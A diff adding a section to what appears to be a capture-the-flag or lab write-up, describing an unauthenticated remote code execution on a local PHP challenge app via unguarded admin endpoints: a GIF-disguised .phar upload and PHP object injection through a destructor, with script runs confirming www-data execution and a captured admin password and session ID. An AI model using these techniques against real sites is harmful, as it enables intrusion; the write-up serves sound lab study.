@@ -199,3 +199,22 @@ $ python3 unintended/importUser.py 'http://localhost:8000'
 [*] Logged in as admin
 [+] Got admin: admin / TF3et30077E0Z8yUJ273 (PHPSESSID=41552069aeb1a6740e335e4e794af031)
 ```
+
+#### Unauthenticated RCE as www-data - Unguarded /admin/ Endpoints
+
+_Credit to **xpnt0**_
+
+Follow-up to the missing access control on `admin/import_user.php` above: the same missing `isadmin` check also applies to `admin/upload_image.php`, so the two RCEs documented in `solutions/rce` (`imageUpload.py`, `deserialize.py`) are reachable with no session at all. The RCE is pre-auth, not a post-admin step. Two routes, both returning `uid=33(www-data)` with no cookie:
+
+- **upload_image.php:** upload a GIF-magic `.phar`, then request it from `/images/`.
+- **import_user.php:** PHP object injection; `Log::__destruct` writes an attacker-controlled `.php` into the web root (the `users` INSERT fails, but the file is still written).
+
+For contrast, `admin/update_motd.php` does have the guard (it redirects to `/index.php` with no session), which is what makes the other two a bug.
+
+```console
+$ python3 unintended/preauthRce.py 'http://localhost:8000'
+[*] phar: uploaded 1a2b3c4d5e6f.phar (no cookie sent)
+[+] phar: RCE confirmed -> uid=33(www-data) gid=33(www-data) groups=33(www-data)
+[*] deserialize: wrote a1b2c3d4e5f6.php via Log::__destruct (no cookie sent)
+[+] deserialize: RCE confirmed -> uid=33(www-data) gid=33(www-data) groups=33(www-data)
+```
